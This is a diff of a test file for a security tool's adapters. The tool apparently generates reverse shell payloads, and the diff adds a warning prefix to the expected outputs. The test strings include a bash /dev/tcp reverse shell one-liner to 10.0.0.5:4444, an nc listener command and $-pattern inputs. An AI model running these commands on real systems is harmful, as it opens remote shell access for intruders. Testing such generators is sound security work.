@@ -2,7 +2,7 @@ import { beforeAll, describe, expect, it } from 'vitest'
 import { ADAPTER_LOADERS, loadAdapter } from '../adapters.js'
 import { parseBlockBody, serializeBlock } from '../blockFormat.js'
 import { formatJSON } from '../../utils/jwtDecoder.js'
-import { listenerCommands, reverseShellPayloads } from '../../utils/reverseShellGenerator.js'
+import { REVERSE_SHELL_WARNING, listenerCommands, reverseShellPayloads } from '../../utils/reverseShellGenerator.js'
 
 const b64url = (obj) => btoa(JSON.stringify(obj)).replace(/=+$/, '').replace(/\+/g, '-').replace(/\//g, '_')
 const header = { alg: 'HS256', typ: 'JWT' }
@@ -66,14 +66,14 @@ describe('pilot adapters', () => {
 
     it('fills the payload and the listener', () => {
       expect(ADAPTERS.revshell.run(input)).toEqual({
-        output: 'bash -i >& /dev/tcp/10.0.0.5/4444 0>&1\n\nListener\nnc -lvnp 4444',
+        output: `WARNING: ${REVERSE_SHELL_WARNING}\nbash -i >& /dev/tcp/10.0.0.5/4444 0>&1\n\nListener\nnc -lvnp 4444`,
       })
       expect(ADAPTERS.revshell.run({ ...input, payload: 'nope' }).error).toBeTruthy()
     })
 
     it('keeps $ patterns in LHOST and LPORT literal', () => {
       expect(ADAPTERS.revshell.run({ ...input, lhost: 'a$&b', lport: "$'1$`" })).toEqual({
-        output: "bash -i >& /dev/tcp/a$&b/$'1$` 0>&1\n\nListener\nnc -lvnp $'1$`",
+        output: `WARNING: ${REVERSE_SHELL_WARNING}\n` + "bash -i >& /dev/tcp/a$&b/$'1$` 0>&1\n\nListener\nnc -lvnp $'1$`",
       })
       expect(ADAPTERS.revshell.run({ ...input, lhost: '$$' }).output).toContain('/dev/tcp/$$/4444')
     })
